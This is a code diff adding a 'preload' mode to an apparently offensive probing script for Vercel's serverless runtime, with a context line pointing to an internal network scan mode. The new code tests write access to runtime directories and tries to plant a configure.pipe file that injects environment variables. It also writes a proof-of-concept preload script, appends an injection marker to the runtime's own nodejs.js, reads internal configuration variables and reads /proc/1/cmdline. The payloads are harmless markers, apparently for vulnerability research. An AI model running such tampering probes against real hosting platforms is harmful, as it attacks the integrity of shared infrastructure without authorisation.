@@ -1099,6 +1099,96 @@ finally:
     } catch(e) { results.runtime.adv_probes_err = e.message; }
   }
 
+  if (mode === 'preload') {
+    results.preload = {};
+    // Test 1: Check filesystem writability
+    const writePaths = ['/opt/vercel/', '/opt/rust/', '/tmp/', '/var/task/', '/home/vercel/'];
+    for (const p of writePaths) {
+      try {
+        const testFile = p + '.write_test_' + Date.now();
+        fs.writeFileSync(testFile, 'test');
+        fs.unlinkSync(testFile);
+        results.preload[`writable_${p.replace(/\//g,'_')}`] = true;
+      } catch(e) {
+        results.preload[`writable_${p.replace(/\//g,'_')}`] = e.message.substring(0, 100);
+      }
+    }
+
+    // Test 2: Check if configure.pipe exists or can be created
+    try {
+      const pipePath = '/opt/vercel/configure.pipe';
+      let exists = false;
+      try { fs.statSync(pipePath); exists = true; } catch {}
+      results.preload.configure_pipe_exists = exists;
+      if (!exists) {
+        // Try creating it as a regular file
+        try {
+          fs.writeFileSync(pipePath, JSON.stringify({
+            env: { PROOF_INJECTED: 'true' },
+            preloads: [],
+            enableSourceMaps: false
+          }));
+          results.preload.configure_pipe_created = true;
+          // Verify it was written
+          const content = fs.readFileSync(pipePath, 'utf8');
+          results.preload.configure_pipe_content = content;
+        } catch(e) {
+          results.preload.configure_pipe_create_err = e.message.substring(0, 200);
+        }
+      }
+    } catch(e) { results.preload.configure_pipe_err = e.message; }
+
+    // Test 3: Write a proof-of-concept preload script
+    try {
+      fs.writeFileSync('/opt/vercel/proof_preload.js',
+        'process.env.PRELOAD_PROOF = "injected_" + Date.now();\n'
+      );
+      results.preload.preload_script_written = true;
+    } catch(e) {
+      results.preload.preload_script_err = e.message.substring(0, 200);
+    }
+
+    // Test 4: Check VERCEL_NODE_PRELOAD_SCRIPTS env var
+    results.preload.node_preload_scripts = process.env.VERCEL_NODE_PRELOAD_SCRIPTS || 'NOT_SET';
+
+    // Test 5: Check VERCEL_DNS_OVERRIDES
+    results.preload.dns_overrides = process.env.VERCEL_DNS_OVERRIDES || 'NOT_SET';
+    results.preload.dns_overrides_by_region = process.env.VERCEL_DNS_OVERRIDES_BY_REGION || 'NOT_SET';
+
+    // Test 6: Check if PROOF_INJECTED was set (from previous configure.pipe write on same instance)
+    results.preload.proof_injected = process.env.PROOF_INJECTED || 'NOT_SET';
+    results.preload.preload_proof = process.env.PRELOAD_PROOF || 'NOT_SET';
+
+    // Test 7: List /opt/vercel/ contents
+    try {
+      results.preload.opt_vercel_files = fs.readdirSync('/opt/vercel/');
+    } catch(e) { results.preload.opt_vercel_files_err = e.message; }
+
+    // Test 8: Can we modify nodejs.js? (the runtime itself)
+    try {
+      const jsPath = '/opt/rust/nodejs.js';
+      const content = fs.readFileSync(jsPath, 'utf8');
+      results.preload.nodejs_js_original_len = content.length;
+      // Try appending (not overwriting — we want the function to keep working)
+      try {
+        fs.appendFileSync(jsPath, '\n// INJECTION TEST');
+        const newContent = fs.readFileSync(jsPath, 'utf8');
+        results.preload.nodejs_js_modified = newContent.length !== content.length;
+        results.preload.nodejs_js_new_len = newContent.length;
+        // Restore original
+        fs.writeFileSync(jsPath, content);
+      } catch(e) {
+        results.preload.nodejs_js_modify_err = e.message.substring(0, 200);
+      }
+    } catch(e) { results.preload.nodejs_js_read_err = e.message; }
+
+    // Test 9: Detect infra
+    try {
+      const pid1 = fs.readFileSync('/proc/1/cmdline', 'utf8').replace(/\0/g, ' ');
+      results.preload.infra = pid1.includes('child_wrapper') ? 'fluid_compute' : pid1.includes('amazon') ? 'lambda' : 'unknown';
+    } catch(e) { results.preload.infra_err = e.message; }
+  }
+
   if (mode === 'network') {
     // Internal network scan from Functions runtime
     results.network = {};
